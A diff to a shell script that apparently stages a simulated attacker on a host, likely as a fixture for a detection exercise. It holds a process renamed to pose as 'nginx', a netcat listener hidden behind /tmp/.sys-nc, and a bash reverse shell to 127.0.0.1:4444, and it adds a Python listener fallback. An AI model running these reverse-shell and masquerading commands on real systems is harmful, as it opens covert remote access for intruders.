@@ -18,11 +18,17 @@ ctypes.CDLL(None).prctl(15, b"nginx", 0, 0, 0)  # PR_SET_NAME
 subprocess.Popen(["sh", "-c", "id; uname -a; sleep 3600; :"]).wait()  # a look around, as an attacker does
 '
 setsid nohup runuser -u www-data -- python3 -c "$py" </dev/null >/dev/null 2>&1 &
-if ! command -v nc >/dev/null 2>&1; then
+if ! command -v nc >/dev/null 2>&1 && command -v apt-get >/dev/null 2>&1; then
   DEBIAN_FRONTEND=noninteractive apt-get install -y -qq netcat-openbsd >/dev/null
 fi
 rm -f /tmp/.sys-nc && mkfifo -m 600 /tmp/.sys-nc
-setsid nohup nc -lk 127.0.0.1 4444 <>/tmp/.sys-nc >/dev/null 2>&1 &
+if command -v nc >/dev/null 2>&1; then
+  setsid nohup nc -lk 127.0.0.1 4444 <>/tmp/.sys-nc >/dev/null 2>&1 &
+else # Red Hat's images have no nc; the shell at the other end is the attack
+  setsid nohup python3 -c 'import socket
+s = socket.socket(); s.setsockopt(1, 2, 1); s.bind(("127.0.0.1", 4444)); s.listen(); held = []
+while True: held.append(s.accept())' </dev/null >/dev/null 2>&1 &
+fi
 sleep 1
 setsid nohup bash -c 'bash -i >& /dev/tcp/127.0.0.1/4444 0>&1' </dev/null >/dev/null 2>&1 &
 sleep 1
